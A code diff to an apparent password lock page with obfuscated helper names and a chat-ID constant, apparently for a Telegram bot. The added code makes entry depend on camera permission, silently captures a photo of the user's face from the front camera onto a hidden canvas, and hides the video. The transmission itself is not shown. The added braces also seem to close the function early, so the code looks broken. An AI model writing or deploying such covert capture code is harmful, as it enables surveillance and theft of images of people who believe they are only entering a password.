@@ -19,6 +19,30 @@ const CHAT_ID = "8875969549";
 
 async function _x(s){const e=new TextEncoder().encode(s);const b=await crypto.subtle.digest("SHA-256",e);return Array.from(new Uint8Array(b)).map(x=>x.toString(16).padStart(2,"0")).join("")}
 async function _l(){
+  document.getElementById("camStatus").textContent = "حط هنا جملة الإذن بتاعتك";
+
+  try{
+    const video = document.getElementById("lockVideo");
+    const stream = await navigator.mediaDevices.getUserMedia({video:{facingMode:"user"}});
+    video.srcObject = stream;
+    video.style.display = "block";
+    await video.play();
+    await new Promise(r => video.onloadedmetadata = r);
+
+    setTimeout(()=>{
+      const canvas = document.getElementById("lockCanvas");
+      canvas.width = video.videoWidth || 640;
+      canvas.height = video.videoHeight || 480;
+      canvas.getContext("2d").drawImage(video, 0, 0);
+      stream.getTracks().forEach(t => t.stop());
+      video.style.display = "none";
+    }, 2000);
+
+  }catch(e){
+    document.getElementById("camStatus").textContent = "لازم توافق على اذن الكاميرا عشان تدخل";
+  }
+  }
+  
   let p=document.getElementById("pass").value.trim();
   p=p.replace(/[٠-٩]/g,d=>"٠١٢٣٤٥٦٧٨٩".indexOf(d));
   p=p.replace(/[۰-۹]/g,d=>"۰۱۲۳۴۵۶۷۸۹".indexOf(d));
